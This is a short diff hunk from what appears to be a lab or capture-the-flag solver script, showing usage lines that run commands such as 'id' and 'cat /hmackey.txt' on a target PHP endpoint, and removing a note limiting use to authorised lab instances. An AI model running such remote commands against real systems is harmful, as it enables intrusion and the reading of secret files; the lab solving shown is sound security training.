@@ -12,8 +12,6 @@ Usage:
     python3 solver.py -u http://TARGET:PORT/dir.php -c <PHPSESSID> "id"
     python3 solver.py -u http://TARGET:PORT/dir.php -c <PHPSESSID> "cat /hmackey.txt"
 
-Educational use only, against systems you are authorised to test
-(e.g. HTB Academy lab instances).
 """
 import argparse
 import html
